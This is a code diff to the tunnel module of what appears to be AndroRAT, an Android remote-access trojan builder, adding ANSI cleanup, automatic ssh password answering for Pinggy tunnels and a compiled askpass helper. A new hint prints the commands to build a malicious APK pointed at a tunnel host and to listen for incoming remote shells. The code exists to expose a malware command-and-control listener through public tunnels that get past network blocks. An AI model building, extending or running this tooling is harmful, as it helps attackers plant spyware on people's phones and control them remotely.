@@ -81,10 +81,18 @@ class Tunnel:
         return self.process.poll() is None
 
 
+ANSI_RE = re.compile(r"\x1b\[[0-9;?]*[A-Za-z]")
+
+
+def _clean_line(line):
+    """Strip ANSI color codes so fancy banners cannot break endpoint parsing."""
+    return ANSI_RE.sub("", line)
+
+
 def _start_and_parse(command, parse, provider, timeout=30, env=None, on_prompt=None):
     try:
         proc = subprocess.Popen(command, stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-                                universal_newlines=True, bufsize=1, env=env)
+                                encoding="utf-8", errors="replace", bufsize=1, env=env)
     except FileNotFoundError:
         raise TunnelError("%s binary not found (tried: %s)" % (provider, " ".join(command)))
     out_q = queue.Queue()
@@ -96,6 +104,8 @@ def _start_and_parse(command, parse, provider, timeout=30, env=None, on_prompt=N
                 if not chunk:
                     break
                 out_q.put(chunk)
+        except Exception as exc:  # keep the stream alive no matter what
+            out_q.put("\n[reader-error] %s\n" % exc)
         finally:
             out_q.put(None)
 
@@ -124,13 +134,13 @@ def _start_and_parse(command, parse, provider, timeout=30, env=None, on_prompt=N
         while "\n" in buffer:
             line, buffer = buffer.split("\n", 1)
             lines.append(line)
-            endpoint = parse(line)
+            endpoint = parse(_clean_line(line))
             if endpoint:
                 break
         if endpoint:
             break
     if not endpoint and buffer:
-        endpoint = parse(buffer)
+        endpoint = parse(_clean_line(buffer))
     if not endpoint:
         proc.terminate()
         tail = "".join((lines + [buffer])[-20:])
@@ -141,6 +151,12 @@ def _start_and_parse(command, parse, provider, timeout=30, env=None, on_prompt=N
                     "or ISP is likely blocking it. Try `--tunnel pinggy` (ssh on port 443, "
                     "rarely blocked), another network (e.g. mobile hotspot), or a different "
                     "pinned --tunnel-port.")
+        elif "allocated port" in lowered:
+            hint = ("\nHint: the tunnel itself started (a remote port was allocated) but the "
+                    "public URL line was not recognized. Read the `tcp://host:port` URL from "
+                    "this ssh window (or dashboard.pinggy.io -> Active Tunnels), then build "
+                    "with it directly: `python androRAT.py --build -i <host> -p <port> -o name.apk` "
+                    "and listen with `python androRAT.py --shell -i 0.0.0.0 -p 8000`.")
         elif "permission denied" in lowered or "password:" in lowered:
             hint = ("\nHint: the ssh login did not go through. If a password prompt appeared, "
                     "type any password (e.g. `pinggy`) and press Enter -- with a Pinggy token "
@@ -202,24 +218,71 @@ def _pinggy_password_hint():
           "(Or skip the prompt entirely with `--tunnel-token <TOKEN>`.)")
 
 
+def _posix_askpass():
+    path = os.path.join(tempfile.gettempdir(), "androrat-askpass.sh")
+    with open(path, "w") as fh:
+        fh.write("#!/bin/sh\necho pinggy\n")
+    os.chmod(path, 0o700)
+    return path
+
+
+def _windows_askpass():
+    """Compile a tiny askpass.exe with the stock .NET compiler (csc).
+
+    The free Pinggy tunnel does not verify the password -- anything passes --
+    so a generated echo program answers the prompt non-interactively. Every
+    step is self-tested; any failure returns None and ssh prompts normally.
+    """
+    out = os.path.join(tempfile.gettempdir(), "androrat-askpass.exe")
+
+    def _works(path):
+        try:
+            r = subprocess.run([path, "test"], capture_output=True, text=True, timeout=5)
+            return bool(r.stdout.strip())
+        except Exception:
+            return False
+
+    if os.path.isfile(out) and _works(out):
+        return out
+    windir = os.environ.get("WINDIR") or r"C:\Windows"
+    csc = None
+    for sub in ("Microsoft.NET\\Framework64\\v4.0.30319",
+                "Microsoft.NET\\Framework\\v4.0.30319"):
+        cand = os.path.join(windir, sub, "csc.exe")
+        if os.path.isfile(cand):
+            csc = cand
+            break
+    if not csc:
+        return None
+    srcp = os.path.join(tempfile.gettempdir(), "androrat-askpass.cs")
+    with open(srcp, "w") as fh:
+        fh.write('using System; class P { static int Main(string[] a) '
+                 '{ Console.WriteLine("pinggy"); return 0; } }')
+    try:
+        r = subprocess.run([csc, "/nologo", "/out:" + out, srcp],
+                           capture_output=True, text=True, timeout=30)
+        if r.returncode != 0:
+            return None
+    except Exception:
+        return None
+    return out if _works(out) else None
+
+
 def start_pinggy(local_port, token=None):
     if not _find_binary("ssh"):
         raise TunnelError("ssh not found on PATH (needed for the Pinggy tunnel)")
     command = _pinggy_command(local_port, token)
+    askpass = _windows_askpass() if os.name == "nt" else _posix_askpass()
     env = None
-    if os.name != "nt":
-        # POSIX: answer the password prompt automatically (any password works)
-        askpass = os.path.join(tempfile.gettempdir(), "androrat-askpass.sh")
-        with open(askpass, "w") as fh:
-            fh.write("#!/bin/sh\necho pinggy\n")
-        os.chmod(askpass, 0o700)
+    if askpass:
         env = dict(os.environ)
         env["SSH_ASKPASS"] = askpass
         env["SSH_ASKPASS_REQUIRE"] = "force"
         env.setdefault("DISPLAY", "none:0")
+    else:
+        _pinggy_password_hint()
     return _start_and_parse(command, parse_pinggy_line, "pinggy",
-                            timeout=90, env=env,
-                            on_prompt=None if env else _pinggy_password_hint)
+                            timeout=90, env=env, on_prompt=_pinggy_password_hint)
 
 
 PROVIDERS = {
